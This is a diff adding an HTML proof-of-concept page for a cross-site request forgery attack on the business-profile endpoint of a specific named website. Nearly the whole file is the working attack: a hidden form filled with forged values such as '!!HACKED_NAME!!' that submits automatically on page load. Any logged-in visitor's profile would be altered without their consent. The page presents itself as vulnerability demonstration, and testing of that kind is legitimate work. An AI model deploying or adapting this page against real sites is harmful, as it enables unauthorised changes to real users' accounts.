@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF PoC - Business Profile Update</title>
+</head>
+<body>
+    <h2>CSRF Attack: Update Business Profile</h2>
+    <p>This page demonstrates how a malicious site can force a logged-in user to update their business profile without their consent.</p>
+
+    <form id="csrfForm" action="https://ridersvet.com.ng/home/controllers/BusinessProfileController.php" method="POST">
+        <input type="hidden" name="action" value="business_info">
+        <input type="hidden" name="name" value="!!HACKED_NAME!!">
+        <input type="hidden" name="industry" value="Security Research">
+        <input type="hidden" name="cac_registration_number" value="00000000000">
+        <input type="hidden" name="founded_year" value="2030">
+        <input type="hidden" name="employee_count" value="1337">
+        <input type="hidden" name="business_description" value="This profile was updated via a CSRF attack. The website is vulnerable.">
+    </form>
+
+    <script>
+        // Automatically submit the form upon page load
+        document.getElementById('csrfForm').submit();
+    </script>
+
+    <p>If the user's business profile name changes to **'!!HACKED\_NAME!!'** after visiting this page while logged in, the application is **VULNERABLE** to CSRF.</p>
+
+</body>
+</html>
